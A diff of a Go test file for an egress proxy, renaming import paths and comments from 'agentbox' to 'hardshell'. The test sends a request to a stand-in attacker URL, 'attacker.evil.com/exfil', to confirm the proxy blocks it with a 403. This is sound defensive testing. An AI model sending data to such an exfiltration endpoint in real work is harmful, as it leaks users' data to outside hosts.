@@ -3,8 +3,8 @@ package hardening
 import (
 	"bufio"
 	"fmt"
-	"github.com/dl4sec/agentbox/internal/agent"
-	"github.com/dl4sec/agentbox/internal/config"
+	"github.com/dl4sec/hardshell/internal/agent"
+	"github.com/dl4sec/hardshell/internal/config"
 	"net"
 	"net/http"
 	"net/http/httptest"
@@ -47,7 +47,7 @@ func TestEgressProxyAllowAndBlock(t *testing.T) {
 		},
 	}
 
-	// 1. Plain HTTP to untrusted domain -> 403 + X-AgentBox-Block-Reason
+	// 1. Plain HTTP to untrusted domain -> 403 + X-HardShell-Block-Reason
 	resp, err := client.Get("http://attacker.evil.com/exfil")
 	if err != nil {
 		t.Fatalf("GET untrusted domain failed: %v", err)
@@ -60,7 +60,7 @@ func TestEgressProxyAllowAndBlock(t *testing.T) {
 		t.Fatalf("expected %s=%q, got %q", BlockReasonHeader, BlockReasonValue, got)
 	}
 
-	// 2. HTTPS CONNECT tunnel to untrusted domain -> 403 + X-AgentBox-Block-Reason before TLS
+	// 2. HTTPS CONNECT tunnel to untrusted domain -> 403 + X-HardShell-Block-Reason before TLS
 	conn, err := net.Dial("tcp", proxyURL.Host)
 	if err != nil {
 		t.Fatalf("dial proxy: %v", err)
